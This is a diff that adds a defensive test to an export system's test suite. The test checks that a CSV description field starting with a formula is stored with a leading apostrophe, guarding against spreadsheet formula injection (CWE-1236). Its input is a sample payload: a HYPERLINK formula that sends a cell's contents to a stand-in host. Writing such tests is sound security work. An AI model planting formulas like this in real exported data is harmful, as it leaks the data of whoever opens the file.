@@ -89,3 +89,16 @@ def test_only_those_who_may_export_evidence_get_a_pack_and_a_pack_is_the_same_by
     files = [manifest_of(download(client, AUDITOR).content)["files"] for _ in range(2)]
     tables = {k: v for k, v in files[0].items() if k not in {"audit_events.csv"}}  # each download is audited
     assert tables == {k: v for k, v in files[1].items() if k not in {"audit_events.csv"}}
+
+
+def test_text_that_starts_like_a_formula_is_written_so_a_spreadsheet_never_runs_it(
+    client: TestClient, ready: None
+) -> None:
+    """CWE-1236: the pack's CSVs are opened in spreadsheets, and a preparer's description is theirs to type."""
+    typed = '=HYPERLINK("http://example.com/?"&A1,"open")'
+    made = create(client, description=typed)
+    r = download(client, CONTROLLER)
+    (journal,) = (j for j in rows(r.content, "journals.csv") if j["journal_id"] == made["journal_id"])
+    assert journal["description"] == "'" + typed  # a leading apostrophe: shown as text, never run
+    assert int(journal["number"]) > 0  # numbers stay numbers
+    assert "formula_guard" in manifest_of(r.content)["csv"]
